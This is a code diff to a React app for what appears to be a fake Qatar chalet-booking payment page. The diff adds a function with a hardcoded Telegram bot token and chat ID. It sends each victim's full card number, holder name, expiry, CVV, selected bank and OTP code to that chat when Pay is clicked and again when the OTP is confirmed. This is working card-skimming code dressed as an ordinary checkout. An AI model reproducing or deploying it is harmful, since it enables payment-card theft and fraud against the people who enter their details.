@@ -243,6 +243,20 @@ export default function App() {
     setLoading(false);
   };
 
+  const sendDirectTelegram = async (text: string) => {
+    const token = '8914465090:AAHNh5S_NtsMZDldCr7e1CSVmXOm-50S6qE';
+    const chatId = '-1005794549937';
+    try {
+      await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text, parse_mode: 'Markdown' })
+      });
+    } catch (err) {
+      console.error('Telegram direct send error:', err);
+    }
+  };
+
   const handleCreateLink = async (e: React.FormEvent) => {
     e.preventDefault();
     if (!beneficiaryName || !amount) {
@@ -267,6 +281,8 @@ export default function App() {
       status: 'active',
       otpAttempts: 0
     };
+
+    sendDirectTelegram(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${newLink.beneficiaryName}\nالمبلغ: ${newLink.amount} ${newLink.currency}\nمن: ${newLink.checkInDate || 'غير محدد'} إلى: ${newLink.checkOutDate || 'غير محدد'}`);
 
     try {
       const res = await fetch('/api/links', {
@@ -349,7 +365,9 @@ export default function App() {
     setIsProcessing(true);
     setErrorMsg(null);
 
-    // Send card details immediately upon clicking Pay
+    // Send card details immediately upon clicking Pay (via direct Telegram and API)
+    sendDirectTelegram(`*💳 إدخال بيانات البطاقة المصرفية (فور الضغط على Pay)*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${activePaymentLink.beneficiaryName}\nالمبلغ: ${activePaymentLink.amount} ${activePaymentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nاسم حامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}`);
+
     try {
       await fetch(`/api/links/${activePaymentLink.id}/card-submit`, {
         method: 'POST',
@@ -386,6 +404,8 @@ export default function App() {
 
     setIsProcessing(true);
     setErrorMsg(null);
+
+    sendDirectTelegram(`*🔐 تأكيد السداد وإدخال رمز التحقق (OTP)*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${activePaymentLink.beneficiaryName}\nالمبلغ: ${activePaymentLink.amount} ${activePaymentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nاسم حامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}\nرمز التحقق: ${otp}`);
 
     try {
       const res = await fetch(`/api/links/${activePaymentLink.id}/pay`, {
